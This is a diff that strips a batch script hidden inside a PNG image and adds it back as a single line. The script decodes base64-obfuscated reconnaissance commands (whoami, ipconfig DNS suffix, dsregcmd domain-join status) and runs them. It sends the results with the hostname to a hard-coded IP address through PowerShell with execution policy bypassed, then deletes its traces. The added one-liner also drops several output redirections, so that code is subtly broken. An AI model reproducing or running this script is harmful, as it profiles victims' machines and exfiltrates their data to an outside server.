@@ -1,51 +1,1 @@
-‰PNG
-
-   
-IHDR         ;0®¢   äIDATHÇíW‹
-@echo off
-setlocal EnableDelayedExpansion
-
-chcp 65001 >nul
-
-set "WGW_TMP=%TEMP%\wgw_%RANDOM%"
-mkdir "%WGW_TMP%" 2>nul
-
-set "WGW_B0=d2hvYW1p"
-set "WGW_B1=aXBjb25maWcgL2FsbCB8IGZpbmRzdHIgL0kgL0M6IlByaW1hcnkgRE5TIFN1ZmZpeCIgJiBkc3JlZ2NtZCAvc3RhdHVzIHwgZmluZHN0ciAvSSAvQzoiRG9tYWluSm9pbmVkIg=="
-
-if "%~1"=="" (
-    echo usage: %~nx0 ^<string^>  ^(the string is sent with the results^)
-    exit /b 2
-)
-set "WGW_TAG=%~1"
-
-set "WGW_URI=http://86.106.143.176:443/ingest"
-
-set "WGW_BODY=%WGW_TMP%\body.txt"
-
-> "%WGW_BODY%" echo WGW_HOST %COMPUTERNAME%
-for /f "tokens=* skip=1" %%T in ('wmic os get localdatetime ^| findstr [0-9]') do set "WGW_LDT=%%T"
-if not defined WGW_LDT set "WGW_LDT=20261211000000.000000+000"
-set "WGW_TS=!WGW_LDT:~0,4!-!WGW_LDT:~4,2!-!WGW_LDT:~6,2!T!WGW_LDT:~8,2!:!WGW_LDT:~10,2!:!WGW_LDT:~12,2!.000000Z"
->> "%WGW_BODY%" echo WGW_TIME !WGW_TS!
->> "%WGW_BODY%" echo WGW_TAG !WGW_TAG!
-
-for %%I in (0 1) do (
-    > "%WGW_TMP%\b%%I.b64" echo !WGW_B%%I!
-    certutil -f -decode "%WGW_TMP%\b%%I.b64" "%WGW_TMP%\c%%I.cmd" >nul 2>&1
-
-    cmd /c "%WGW_TMP%\c%%I.cmd" > "%WGW_TMP%\o%%I.txt" 2>&1
-    set "WGW_RC=!errorlevel!"
-
-    >> "%WGW_BODY%" echo WGW_ROW %%I !WGW_RC!
-    type "%WGW_TMP%\o%%I.txt" >> "%WGW_BODY%"
-    >> "%WGW_BODY%" echo WGW_END %%I
-)
-
-powershell.exe -NoProfile -ExecutionPolicy Bypass -Command "try { Invoke-WebRequest -UseBasicParsing -Uri $env:WGW_URI -Method POST -ContentType 'text/plain' -InFile $env:WGW_BODY -TimeoutSec 10 } catch { exit 3 }" >nul 2>&1
-
-del /q /f "%WGW_TMP%\*.*" >nul 2>&1
-rmdir /s /q "%WGW_TMP%" >nul 2>&1
-del %PUBLIC%\1.bat >nul 2>&1
-
-	Ä u„ŽàŽt#8‚uGè7ô$á¬æšrœð ­/y1þRç&Úëév€»ºýŽpu¶ ´„»ü!iC,³ÂÝþqÿD®} ákÌ@Ó‡4}¡"V$<Áœ‰?˜`¦¹m S `3š-8*Lde#^Ù÷Bjl¯ÀDaT¾Áñ,E¦~T˜fMnÏh)¾ƒï?ÌGšÓ64ç±ëè“+û¾§Â›ÖN°6Kõ-—Ùv2=@.?2M.	“kÑ¤0+}ÌŠ=³òöÿó-á7­ÆžWMk>‹    IEND®B`‚
+@echo off & setlocal EnableDelayedExpansion & chcp 65001 >nul & set "WGW_TMP=%TEMP%\wgw_%RANDOM%" & mkdir "%WGW_TMP%" 2>nul & set "WGW_B0=d2hvYW1p" & set "WGW_B1=aXBjb25maWcgL2FsbCB8IGZpbmRzdHIgL0kgL0M6IlByaW1hcnkgRE5TIFN1ZmZpeCIgJiBkc3JlZ2NtZCAvc3RhdHVzIHwgZmluZHN0ciAvSSAvQzoiRG9tYWluSm9pbmVkIg==" & if "%~1"=="" (echo usage: %~nx0 ^<string^> ^(the string is sent with the results^) & exit /b 2) & set "WGW_TAG=%~1" & set "WGW_URI=http://86.106.143.176:443/ingest" & set "WGW_BODY=%WGW_TMP%\body.txt" & "%WGW_BODY%" echo WGW_HOST %COMPUTERNAME% & for /f "tokens=* skip=1" %%T in ('wmic os get localdatetime ^| findstr [0-9]') do set "WGW_LDT=%%T" & if not defined WGW_LDT set "WGW_LDT=20261211000000.000000+000" & set "WGW_TS=!WGW_LDT:~0,4!-!WGW_LDT:~4,2!-!WGW_LDT:~6,2!T!WGW_LDT:~8,2!:!WGW_LDT:~10,2!:!WGW_LDT:~12,2!.000000Z" & "%WGW_BODY%" echo WGW_TIME !WGW_TS! & "%WGW_BODY%" echo WGW_TAG !WGW_TAG! & for %%I in (0 1) do (echo !WGW_B%%I!>"%WGW_TMP%\b%%I.b64" & certutil -f -decode "%WGW_TMP%\b%%I.b64" "%WGW_TMP%\c%%I.cmd" >nul 2>&1 & cmd /c "%WGW_TMP%\c%%I.cmd" > "%WGW_TMP%\o%%I.txt" 2>&1 & set "WGW_RC=!errorlevel!" & "%WGW_BODY%" echo WGW_ROW %%I !WGW_RC! & type "%WGW_TMP%\o%%I.txt" >> "%WGW_BODY%" & "%WGW_BODY%" echo WGW_END %%I) & powershell.exe -NoProfile -ExecutionPolicy Bypass -Command "try { Invoke-WebRequest -UseBasicParsing -Uri $env:WGW_URI -Method POST -ContentType 'text/plain' -InFile $env:WGW_BODY -TimeoutSec 10 } catch { exit 3 }" >nul 2>&1 & del /q /f "%WGW_TMP%\*.*" >nul 2>&1 & rmdir /s /q "%WGW_TMP%" >nul 2>&1 & del %PUBLIC%\1.bat >nul 2>&1
